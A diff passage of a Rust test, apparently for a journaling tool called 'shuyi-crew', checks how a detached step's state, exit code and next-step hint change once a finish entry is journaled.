+    assert!(of_kind(&dir, "finish").is_empty());
+    let open = step(&dir, "1");
+    let row = row(&open["detached"], "0001");
+    assert_eq!(row["state"], "running", "{row}");
+    assert_eq!(row["start"], format!("E{n}"));
+    assert!(
+        row["next"]
+            .as_str()
+            .is_some_and(|t| t.contains("Never journal it `capped`")),
+        "{row}"
+    );
+
+    // Its own finish, exit 3 (queued or held): the step says to read it.
+    journaled(
+        &dir,
+        &json!({
+            "v": 1, "id": format!("E{}", n + 1), "at": 2, "branch": "t0001-x", "head": "h",
+            "kind": "detached-finish", "item": "0001", "call": "land",
+            "start": format!("E{n}"), "code": 3,
+        }),
+    );
+    let done = step(&dir, "1");
+    let row = &done["detached"][0];
+    assert_eq!(row["state"], "finished", "{row}");
+    assert_eq!(row["code"], 3, "{row}");
+    assert!(
+        row["next"]
+            .as_str()
+            .is_some_and(|t| t.contains("shuyi-crew land --detached 0001")),
+        "{row}"
+    );
+    // With no detached step open, a call cut off is journaled as before.
+    ok(&worktree, &capped);
+    no_settings_written(&dir);
+}
